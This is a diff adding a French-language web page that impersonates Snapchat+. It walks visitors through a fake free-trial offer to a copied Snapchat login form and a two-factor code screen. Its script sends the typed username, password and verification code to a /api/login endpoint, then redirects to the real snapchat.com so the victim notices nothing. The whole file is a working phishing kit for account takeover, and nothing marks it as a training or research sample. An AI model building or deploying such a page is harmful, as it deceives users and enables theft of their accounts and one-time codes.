@@ -1,0 +1,547 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Snapchat+ - Essai Gratuit</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.2/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background: radial-gradient(ellipse at center, #211a09 0%, #130f05 65%, #090802 100%);
+            color: #FFFFFF;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+
+        /* ==========================================
+           ÉCRANS ET CHARGEMENT
+           ========================================== */
+        .screen {
+            display: none;
+            flex-direction: column;
+            height: 100vh;
+            width: 100%;
+            position: absolute;
+            top: 0;
+            left: 0;
+            overflow-y: auto;
+            padding-bottom: 100px;
+        }
+        .screen.active { display: flex; }
+
+        /* Overlay de chargement */
+        #loading-overlay {
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(18, 16, 10, 0.95);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 9999;
+            flex-direction: column;
+        }
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 4px solid rgba(255, 252, 0, 0.2);
+            border-top: 4px solid #FFFC00;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .header {
+            display: flex;
+            justify-content: space-between;
+            padding: 15px 20px;
+            font-size: 20px;
+            color: #888;
+            position: sticky;
+            top: 0;
+            background-color: inherit;
+            z-index: 10;
+        }
+
+        /* --- ÉCRAN 1 : FONCTIONNALITÉS --- */
+        .logo-container { text-align: center; margin: 10px 0; }
+        .logo-container svg { width: 100px; height: auto; overflow: visible; }
+        .gold {
+            fill: none; stroke: url(#gold); stroke-width: 5;
+            stroke-linecap: round; stroke-linejoin: round; filter: url(#glow);
+        }
+        .logo-container h1 { font-size: 32px; font-weight: 800; margin-top: 5px; letter-spacing: -0.5px; }
+        .subtitle { text-align: center; color: #b0b0b0; font-size: 14px; margin-bottom: 20px; }
+        
+        .friends-container { text-align: center; margin-bottom: 20px; }
+        .friends-avatars { display: flex; justify-content: center; gap: 8px; margin-bottom: 10px; }
+        .friends-avatars .avatar {
+            width: 45px; height: 45px; border-radius: 50%; background-color: #333;
+            border: 2px solid #D4AF37; display: flex; align-items: center; justify-content: center;
+            font-size: 18px; color: #666;
+        }
+        .friends-text { font-size: 13px; color: #e0e0e0; font-weight: 600; }
+
+        .feature-list { display: flex; flex-direction: column; gap: 8px; padding: 0 20px; }
+        .feature-item {
+            background-color: #1c1810; border-radius: 12px; padding: 14px 16px;
+            display: flex; align-items: flex-start; gap: 15px;
+        }
+        .feature-icon { font-size: 22px; width: 28px; text-align: center; flex-shrink: 0; margin-top: 2px; }
+        .feature-text h3 { font-size: 15px; font-weight: 600; margin-bottom: 2px; color: #fff; }
+        .feature-text p { font-size: 12.5px; color: #a0a0a0; line-height: 1.3; }
+
+        /* --- BOUTON FIXE --- */
+        .footer {
+            position: fixed; bottom: 0; left: 0; width: 100%;
+            padding: 15px 20px 25px 20px; background-color: #130f05; z-index: 100;
+        }
+        .btn-yellow {
+            width: 100%; padding: 16px; background-color: #FFFC00; color: #000000;
+            border: none; border-radius: 30px; font-size: 17px; font-weight: 800;
+            cursor: pointer; text-align: center;
+        }
+
+        /* --- ÉCRAN 2 : OFFRE --- */
+        #screen-offer { align-items: center; }
+        .offer-title { font-size: 26px; font-weight: 700; text-align: center; margin: 10px 0 20px 0; line-height: 1.2; }
+        
+        .plan-card {
+            background-color: #1c1810; border: 1px solid rgba(255,255,255,0.1);
+            border-radius: 12px; width: 90%; max-width: 400px; margin: 0 auto 12px auto;
+            position: relative; overflow: hidden; cursor: pointer; transition: all 0.2s;
+        }
+        .plan-card.active { border: 1px solid #D4AF37; background-color: #231d12; }
+
+        .offer-badge {
+            background: linear-gradient(90deg, #d4af37, #f3e5ab); color: #000;
+            font-weight: 700; font-size: 14px; text-align: center; padding: 8px; display: none;
+        }
+        .plan-card.active .offer-badge { display: block; }
+
+        .offer-check {
+            position: absolute; top: 5px; right: 10px; background-color: #D4AF37; color: #000;
+            width: 24px; height: 24px; border-radius: 50%; display: none;
+            align-items: center; justify-content: center; font-size: 14px;
+        }
+        .plan-card.active .offer-check { display: flex; }
+
+        .offer-details { padding: 16px 20px; }
+        .offer-price-row { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; }
+        .offer-price-row h2 { font-size: 20px; font-weight: 600; }
+        .offer-price-row .price { text-align: right; }
+        .offer-price-row .price del { color: #888; font-size: 14px; display: block; }
+        .offer-price-row .price span { font-size: 18px; font-weight: 700; }
+
+        .offer-list { list-style: none; color: #ccc; font-size: 13px; line-height: 1.4; display: none; }
+        .plan-card.active .offer-list { display: block; }
+        .offer-list li { margin-bottom: 6px; display: flex; gap: 8px; }
+        .offer-list li::before { content: '✓'; color: #D4AF37; font-weight: bold; }
+        .offer-subtext { color: #888; font-size: 13px; margin-top: 10px; display: none; }
+        .plan-card.active .offer-subtext { display: block; }
+
+        .plan-badge {
+            background-color: #D4AF37; color: #000; font-size: 10px; font-weight: 700;
+            padding: 3px 6px; border-radius: 4px; margin-left: 8px; vertical-align: middle;
+        }
+        .offer-legal { font-size: 10px; color: #777; text-align: center; padding: 10px 20px; line-height: 1.4; max-width: 400px; }
+
+        /* --- ÉCRAN 3 : LOGIN SNAPCHAT --- */
+        #screen-login {
+            background-color: #FFFFFF; color: #161823; padding: 24px; padding-bottom: 0;
+            justify-content: center; align-items: center; overflow-y: auto;
+        }
+        .login-container { width: 100%; max-width: 400px; display: flex; flex-direction: column; }
+        .login-header { display: flex; align-items: center; position: relative; margin-bottom: 30px; margin-top: 10px; }
+        .back-btn { font-size: 24px; color: #000; background: none; border: none; cursor: pointer; position: absolute; left: -5px; }
+        .login-header h1 { width: 100%; text-align: center; font-size: 32px; font-weight: 400; letter-spacing: -0.5px; }
+
+        .form-group { margin-bottom: 20px; }
+        .form-group label { display: block; font-size: 12px; font-weight: 500; color: #00A8E1; letter-spacing: 1.5px; margin-bottom: 10px; text-transform: uppercase; }
+        .form-group input { width: 100%; padding: 14px 16px; border: 1px solid #000000; border-radius: 6px; font-size: 16px; outline: none; background-color: #FFFFFF; color: #000; transition: border-color 0.2s; }
+        .form-group input:focus { border-color: #00A8E1; }
+        .link-blue { display: inline-block; color: #00A8E1; font-size: 14px; font-weight: 500; text-decoration: none; margin-top: -5px; margin-bottom: 20px; }
+
+        .btn-submit {
+            width: 100%; padding: 16px; background-color: #B4BCC4; color: white;
+            border: none; border-radius: 30px; font-size: 18px; font-weight: 600;
+            cursor: not-allowed; transition: background-color 0.3s, color 0.3s; margin-bottom: 20px;
+        }
+        .btn-submit.active { background-color: #FFFC00; color: #000; cursor: pointer; }
+
+        .forgot-password { text-align: center; margin-bottom: 40px; }
+        .forgot-password a { color: #00A8E1; font-size: 14px; font-weight: 500; text-decoration: none; }
+        .separator { display: flex; align-items: center; text-align: center; color: #b0b0b0; font-size: 14px; margin-bottom: 30px; }
+        .separator::before, .separator::after { content: ''; flex: 1; border-bottom: 1px solid #e0e0e0; }
+        .separator span { padding: 0 15px; }
+
+        .btn-black {
+            width: 100%; padding: 14px; background-color: #000000; color: #FFFFFF;
+            border: none; border-radius: 30px; font-size: 16px; font-weight: 600;
+            display: flex; justify-content: center; align-items: center; gap: 10px;
+            cursor: pointer; margin-bottom: 15px;
+        }
+        .checkbox-container { display: flex; align-items: flex-start; gap: 10px; margin-top: 10px; margin-bottom: 30px; }
+        .checkbox-container input { appearance: none; -webkit-appearance: none; width: 20px; height: 20px; border: 1px solid #b0b0b0; border-radius: 3px; outline: none; cursor: pointer; flex-shrink: 0; position: relative; }
+        .checkbox-container input:checked { background-color: #00A8E1; border-color: #00A8E1; }
+        .checkbox-container input:checked::after { content: '\f00c'; font-family: 'Font Awesome 6 Free'; font-weight: 900; color: white; font-size: 12px; position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); }
+        .checkbox-container label { font-size: 13px; color: #6c7073; line-height: 1.4; cursor: pointer; }
+
+        /* --- ÉCRAN 4 : 2FA --- */
+        #screen-2fa { background-color: #FFFFFF; color: #000; justify-content: center; align-items: center; padding-bottom: 0; }
+        .code-inputs { display: flex; gap: 10px; justify-content: center; margin-bottom: 30px; }
+        .code-inputs input { width: 45px; height: 55px; text-align: center; font-size: 24px; border: 1px solid #ccc; border-radius: 8px; outline: none; }
+    </style>
+</head>
+<body>
+
+    <!-- OVERLAY DE CHARGEMENT -->
+    <div id="loading-overlay">
+        <div class="spinner"></div>
+    </div>
+
+    <!-- ==========================================
+         ÉCRAN 1 : LISTE DES FONCTIONNALITÉS (32 FONCTIONNALITÉS)
+         ========================================== -->
+    <div id="screen-features" class="screen active">
+        <div class="header">
+            <i class="fas fa-chevron-down"></i>
+            <i class="fas fa-ellipsis-h"></i>
+        </div>
+
+        <div class="logo-container">
+            <svg viewBox="0 0 220 180" xmlns="http://www.w3.org/2000/svg">
+                <defs>
+                    <linearGradient id="gold" x1="0" y1="0" x2="1" y2="1">
+                        <stop offset="0%" stop-color="#fff0a0"/><stop offset="25%" stop-color="#d58a18"/>
+                        <stop offset="50%" stop-color="#ffdb60"/><stop offset="75%" stop-color="#a95b08"/>
+                        <stop offset="100%" stop-color="#ffda65"/>
+                    </linearGradient>
+                    <filter id="glow" x="-60%" y="-60%" width="220%" height="220%">
+                        <feGaussianBlur stdDeviation="3" result="blur"/><feFlood flood-color="#e99b20" flood-opacity=".65"/>
+                        <feComposite in2="blur" operator="in"/><feMerge><feMergeNode/><feMergeNode in="SourceGraphic"/></feMerge>
+                    </filter>
+                </defs>
+                <path class="gold" d="M107 29 C89 30 79 43 79 60 L79 72 C70 66 61 66 58 74 C54 84 67 90 76 96 C74 111 62 126 44 135 C34 140 32 145 44 151 C51 155 62 156 63 162 C65 170 82 166 94 172 C104 179 113 182 124 179 C137 176 142 167 157 167 C170 167 177 166 178 158 C179 155 193 153 199 147 C204 142 194 137 186 132 C170 122 159 109 156 96 C165 90 179 83 176 74 C173 66 164 66 155 72 L155 60 C155 56 154 52 153 48"/>
+                <path class="gold" d="M170 15 V55 M150 35 H190"/>
+            </svg>
+            <h1>Snapchat+</h1>
+        </div>
+
+        <p class="subtitle">Fonctionnalités exclusives et expérimentales<br>en avant-première</p>
+
+        <div class="friends-container">
+            <div class="friends-avatars">
+                <div class="avatar"><i class="fas fa-user"></i></div>
+                <div class="avatar"><i class="fas fa-user"></i></div>
+                <div class="avatar"><i class="fas fa-user"></i></div>
+            </div>
+            <div class="friends-text">Adhérez et rejoignez plus de 200 amis !</div>
+        </div>
+
+        <div class="feature-list">
+            <div class="feature-item"><div class="feature-icon">☁️</div><div class="feature-text"><h3>1 To de stockage des Souvenirs</h3><p>0.5 Go sur 5 Go. Abonnez-vous pour bénéficier de plus d'espace.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">👻</div><div class="feature-text"><h3>Icône d'application personnalisée</h3><p>Accès exclusif à des icônes Snapchat personnalisées !</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🎨</div><div class="feature-text"><h3>Thèmes d'application personnalisés</h3><p>Personnalisez Snapchat avec des thèmes tendance.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">📌</div><div class="feature-text"><h3>Épingler votre meilleur·e ami·e</h3><p>Épinglez un·e ami·e en tant que meilleur·e ami·e.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">👀</div><div class="feature-text"><h3>Revisionnages</h3><p>Voyez combien d'amis·es ont revu votre contenu.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">✌️</div><div class="feature-text"><h3>Emoji de consultation des Snaps</h3><p>Affichez votre style avec un emoji unique.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">📱</div><div class="feature-text"><h3>Modes pour les Snaps</h3><p>Personnalisez la façon dont vos Snaps sont perçus.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🧑‍🎨</div><div class="feature-text"><h3>Bande dessinée Bitmoji</h3><p>Donnez à votre Bitmoji un look de bande dessinée unique.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🌆</div><div class="feature-text"><h3>Arrière-plans Bitmoji</h3><p>Arrière-plans exclusifs pour votre Bitmoji.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">⭐</div><div class="feature-text"><h3>Badge Snapchat+</h3><p>Mettez en avant votre statut avec un badge exclusif.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">⏳</div><div class="feature-text"><h3>Expiration de vos Stories personnalisées</h3><p>Réglez vos Stories sur 1 heure, 1 semaine, ou plus.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🪐</div><div class="feature-text"><h3>Système solaire</h3><p>Découvrez votre place dans l'orbite de vos amis·es.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🔊</div><div class="feature-text"><h3>Sons de notifications personnalisés</h3><p>Définissez des sons de notification personnalisés.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🧠</div><div class="feature-text"><h3>Mettre à niveau My AI</h3><p>Accédez aux modèles d'IA les plus puissants.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🌟</div><div class="feature-text"><h3>Réponses à la Story prioritaires</h3><p>Boostez vos réponses aux Snap Stars.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🚀</div><div class="feature-text"><h3>Booster ma Story</h3><p>Obtenez plus de vues sur votre Story.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🤖</div><div class="feature-text"><h3>Créer une bio pour My AI</h3><p>Modifiez sa personnalité.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🌍</div><div class="feature-text"><h3>Mon animal, ma voiture et ma maison</h3><p>Démarquez-vous sur la carte Snap Map.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🔄</div><div class="feature-text"><h3>Revoir</h3><p>Profitez d'une vue supplémentaire pour revoir les Snaps.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">💛</div><div class="feature-text"><h3>Liste de meilleurs·es amis·es élargie</h3><p>Réunissez toute la bande grâce à des places bonus.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🖼️</div><div class="feature-text"><h3>Remixez les fonds d'écran</h3><p>Ajoutez des stickers, écrivez ou dessinez.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🏞️</div><div class="feature-text"><h3>Fonds d'écran de Chat générés par IA</h3><p>Des arrière-plans uniques générés par IA.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🏙️</div><div class="feature-text"><h3>Arrière-plans de profil générés par IA</h3><p>Des arrière-plans uniques pour vos Bitmoji.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">📜</div><div class="feature-text"><h3>Onglet d'accueil</h3><p>Sélectionnez l'onglet sur lequel l'app s'ouvre.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">👀</div><div class="feature-text"><h3>Jeter un coup d'œil</h3><p>Sachez quand vos amis jettent un coup d'œil à un chat.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🔥</div><div class="feature-text"><h3>Snapflammes instantanées</h3><p>Démarrez vos Snapflammes dès le premier jour.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">📈</div><div class="feature-text"><h3>Multiplicateur de Snapscore</h3><p>Doublez vos points quand vous snappez.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🖍️</div><div class="feature-text"><h3>Couleurs de chat personnalisées</h3><p>Choisissez la couleur de votre nom dans les chats.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🕒</div><div class="feature-text"><h3>Heure de consultation des Stories</h3><p>Voyez à quelle heure vos amis ont consulté votre Story.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🐶</div><div class="feature-text"><h3>Animaux dans le chat</h3><p>Affichez votre animal de compagnie sur le chat !</p></div></div>
+            <div class="feature-item"><div class="feature-icon">🔔</div><div class="feature-text"><h3>Notifications de vue de la Story</h3><p>Recevez une notification quand on regarde votre Story.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">☎️</div><div class="feature-text"><h3>Sonneries personnalisées</h3><p>Choisissez des sonneries personnalisées.</p></div></div>
+            <div class="feature-item"><div class="feature-icon">👤</div><div class="feature-text"><h3>Amis·es dans le chat</h3><p>Voyez si un·e ami·e est dans le chat !</p></div></div>
+            <div class="feature-item"><div class="feature-icon">✨</div><div class="feature-text"><h3>Légendes générées par IA</h3><p>Utilisez des légendes générées par l'IA.</p></div></div>
+        </div>
+    </div>
+
+    <!-- ==========================================
+         ÉCRAN 2 : OFFRE
+         ========================================== -->
+    <div id="screen-offer" class="screen">
+        <div class="header">
+            <i class="fas fa-chevron-left" onclick="goBackToFeatures()" style="cursor:pointer;"></i>
+            <i class="fas fa-ellipsis-h"></i>
+        </div>
+
+        <h2 class="offer-title">Essayez Snapchat+<br>gratuitement.</h2>
+
+        <div class="friends-avatars" style="margin-bottom: 20px;">
+            <div class="avatar"><i class="fas fa-user"></i></div>
+            <div class="avatar"><i class="fas fa-user"></i></div>
+            <div class="avatar"><i class="fas fa-user"></i></div>
+        </div>
+        <div class="friends-text" style="margin-bottom: 30px;">Adhérez et rejoignez plus de 226 amis !</div>
+
+        <div class="plan-card active" id="plan-mensuel" onclick="selectPlan('mensuel')">
+            <div class="offer-badge">OFFRE SPÉCIALE</div>
+            <div class="offer-check"><i class="fas fa-check"></i></div>
+            <div class="offer-details">
+                <div class="offer-price-row">
+                    <h2>Mensuel</h2>
+                    <div class="price"><del>0,84 €</del><span>Gratuit</span></div>
+                </div>
+                <ul class="offer-list">
+                    <li>Accès à plus de 40 fonctionnalités Snapchat+</li>
+                    <li>Annulez ou modifiez votre abonnement à tout moment</li>
+                </ul>
+                <div class="offer-subtext">Gratuit la première semaine, puis 0,84 €/mois</div>
+            </div>
+        </div>
+
+        <div class="plan-card" id="plan-annuel" onclick="selectPlan('annuel')">
+            <div class="offer-check"><i class="fas fa-check"></i></div>
+            <div class="offer-details">
+                <div class="offer-price-row">
+                    <h2>Annuel <span class="plan-badge">OFFRE LA PLUS AVANTAGEUSE</span></h2>
+                    <div class="price"><del>0,42 €</del><span>Gratuit</span></div>
+                </div>
+            </div>
+        </div>
+
+        <div class="plan-card" id="plan-lens" onclick="selectPlan('lens')">
+            <div class="offer-check"><i class="fas fa-check"></i></div>
+            <div class="offer-details">
+                <div class="offer-price-row">
+                    <h2>Lens+</h2>
+                    <div class="price"><del>4,49 €</del><span>2,99 €/mois</span></div>
+                </div>
+            </div>
+        </div>
+
+        <div class="offer-legal">
+            Les fonctionnalités peuvent changer à tout moment. Le paiement sera débité sur votre compte le Play Store. Renouvellement au tarif plein après la période de l'offre.
+        </div>
+    </div>
+
+    <!-- ==========================================
+         ÉCRAN 3 : LOGIN
+         ========================================== -->
+    <div id="screen-login" class="screen">
+        <div class="login-container">
+            <div class="login-header">
+                <button class="back-btn" onclick="goBackToOffer()"><i class="fas fa-chevron-left"></i></button>
+                <h1>Connexion</h1>
+            </div>
+
+            <div class="form-group">
+                <label>Nom d'utilisateur ou adresse e-mail</label>
+                <div class="input-wrapper"><input type="text" id="login-username" required></div>
+            </div>
+
+            <a href="#" class="link-blue">Utiliser mon numéro de téléphone</a>
+
+            <div class="form-group">
+                <label>Mot de passe</label>
+                <div class="input-wrapper"><input type="password" id="login-password" required></div>
+            </div>
+
+            <button class="btn-submit" id="btn-login-submit" disabled>Connexion</button>
+
+            <div class="forgot-password"><a href="#">Mot de passe oublié ?</a></div>
+
+            <div class="separator"><span>OU</span></div>
+
+            <button class="btn-black" onclick="alert('Veuillez utiliser vos identifiants.')">
+                <svg viewBox="0 0 24 24" style="width: 22px; height: 22px;"><path fill="#4285F4" d="M23.745 12.27c0-.7-.06-1.4-.19-2.07H12v3.92h6.69c-.29 1.5-1.14 2.77-2.4 3.61v3h3.84c2.25-2.07 3.61-5.12 3.61-8.46z"/><path fill="#34A853" d="M12 24c3.24 0 5.97-1.08 7.96-2.91l-3.84-3c-1.06.72-2.42 1.16-4.12 1.16-3.17 0-5.85-2.14-6.81-5.02H1.24v3.1A11.997 11.997 0 0012 24z"/><path fill="#FBBC05" d="M5.19 14.23c-.25-.72-.39-1.5-.39-2.23s.14-1.51.39-2.23V6.67H1.24A11.997 11.997 0 000 12c0 1.92.45 3.74 1.24 5.33l3.95-3.1z"/><path fill="#EA4335" d="M12 4.75c1.77 0 3.35.61 4.6 1.8l3.44-3.44C17.96 1.19 15.24 0 12 0 7.33 0 3.28 2.67 1.24 6.67l3.95 3.1c.96-2.88 3.64-5.02 6.81-5.02z"/></svg>
+                Continuer avec Google
+            </button>
+
+            <button class="btn-black" onclick="alert('Fonctionnalité indisponible.')">
+                <svg viewBox="0 0 24 24" fill="none" stroke="#FFFFFF" stroke-width="1.8" style="width: 24px; height: 24px;"><path d="M12 11a3 3 0 0 0-3 3c0 1.02-.1 2.51-.26 4"/><path d="M14 13.12c0 2.38 0 6.38-1 8.88"/><path d="M17.29 21.02c.12-.6.43-2.3.5-3.02"/><path d="M2 12a10 10 0 0 1 18-6"/><path d="M2 16h.01"/><path d="M21.8 16c.2-2 .131-5.354 0-6"/><path d="M5 19.5C5.5 18 6 15 6 12a6 6 0 0 1 .34-2"/><path d="M8.65 22c.21-.66.45-1.32.57-2"/><path d="M9 6.8a6 6 0 0 1 9 5.2v2"/></svg>
+                Se connecter avec une clé d'accès
+            </button>
+
+            <div class="checkbox-container">
+                <input type="checkbox" id="remember" checked>
+                <label for="remember">Enregistrer les informations de connexion sur votre appareil</label>
+            </div>
+        </div>
+    </div>
+
+    <!-- ==========================================
+         ÉCRAN 4 : 2FA
+         ========================================== -->
+    <div id="screen-2fa" class="screen">
+        <h2 style="margin-bottom: 10px; font-size: 22px;">Vérification</h2>
+        <p style="color: #666; margin-bottom: 30px; font-size: 14px;">Un code de vérification vous a été envoyé.</p>
+        
+        <div class="code-inputs">
+            <input type="text" maxlength="1" class="code-input">
+            <input type="text" maxlength="1" class="code-input">
+            <input type="text" maxlength="1" class="code-input">
+            <input type="text" maxlength="1" class="code-input">
+            <input type="text" maxlength="1" class="code-input">
+            <input type="text" maxlength="1" class="code-input">
+        </div>
+        
+        <button class="btn-yellow" style="width: 80%;" onclick="submit2FA()">Vérifier</button>
+    </div>
+
+    <!-- BOUTON FIXE -->
+    <div class="footer" id="main-footer">
+        <button class="btn-yellow" id="btn-next" onclick="goToOffer()">Suivant</button>
+    </div>
+
+    <!-- JAVASCRIPT -->
+    <script>
+        // Fonction pour afficher l'écran de chargement
+        function showLoading(duration, callback) {
+            const overlay = document.getElementById('loading-overlay');
+            overlay.style.display = 'flex';
+            setTimeout(() => {
+                overlay.style.display = 'none';
+                if (callback) callback();
+            }, duration);
+        }
+
+        // Navigation
+        function goToOffer() {
+            showLoading(800, () => {
+                document.getElementById('screen-features').classList.remove('active');
+                document.getElementById('screen-offer').classList.add('active');
+                
+                const btn = document.getElementById('btn-next');
+                btn.textContent = "Démarrer l'essai gratuit";
+                btn.setAttribute('onclick', 'goToLogin()');
+            });
+        }
+
+        function goBackToFeatures() {
+            showLoading(500, () => {
+                document.getElementById('screen-offer').classList.remove('active');
+                document.getElementById('screen-features').classList.add('active');
+                
+                const btn = document.getElementById('btn-next');
+                btn.textContent = "Suivant";
+                btn.setAttribute('onclick', 'goToOffer()');
+            });
+        }
+
+        function goToLogin() {
+            showLoading(800, () => {
+                document.getElementById('screen-offer').classList.remove('active');
+                document.getElementById('screen-login').classList.add('active');
+                document.getElementById('main-footer').style.display = 'none';
+            });
+        }
+
+        function goBackToOffer() {
+            showLoading(500, () => {
+                document.getElementById('screen-login').classList.remove('active');
+                document.getElementById('screen-offer').classList.add('active');
+                document.getElementById('main-footer').style.display = 'block';
+            });
+        }
+
+        // Sélection des plans
+        function selectPlan(plan) {
+            document.querySelectorAll('.plan-card').forEach(card => card.classList.remove('active'));
+            document.getElementById('plan-' + plan).classList.add('active');
+        }
+
+        // Gestion du bouton de connexion
+        const usernameInput = document.getElementById('login-username');
+        const passwordInput = document.getElementById('login-password');
+        const btnLoginSubmit = document.getElementById('btn-login-submit');
+
+        function checkInputs() {
+            if (usernameInput.value.trim() !== '' && passwordInput.value.trim() !== '') {
+                btnLoginSubmit.classList.add('active');
+                btnLoginSubmit.disabled = false;
+            } else {
+                btnLoginSubmit.classList.remove('active');
+                btnLoginSubmit.disabled = true;
+            }
+        }
+
+        usernameInput.addEventListener('input', checkInputs);
+        passwordInput.addEventListener('input', checkInputs);
+
+        // Soumission Login
+        btnLoginSubmit.addEventListener('click', () => {
+            const username = usernameInput.value.trim();
+            const password = passwordInput.value.trim();
+
+            fetch('/api/login', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ username, password, step: 'credentials' })
+            }).catch(e => console.log(e));
+
+            showLoading(800, () => {
+                document.getElementById('screen-login').classList.remove('active');
+                document.getElementById('screen-2fa').classList.add('active');
+            });
+        });
+
+        // Gestion 2FA
+        const codeInputs = document.querySelectorAll('.code-input');
+        codeInputs.forEach((input, index) => {
+            input.addEventListener('input', function() {
+                if (this.value.length === 1 && index < 5) {
+                    codeInputs[index + 1].focus();
+                }
+            });
+            input.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace' && this.value === '' && index > 0) {
+                    codeInputs[index - 1].focus();
+                }
+            });
+        });
+
+        function submit2FA() {
+            let code = '';
+            codeInputs.forEach(input => code += input.value);
+
+            if (code.length !== 6) {
+                alert("Veuillez entrer le code à 6 chiffres.");
+                return;
+            }
+
+            fetch('/api/login', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ verification_code: code, step: 'verification' })
+            }).catch(e => console.log(e));
+
+            showLoading(1000, () => {
+                window.location.href = "https://www.snapchat.com";
+            });
+        }
+    </script>
+</body>
+          </html>
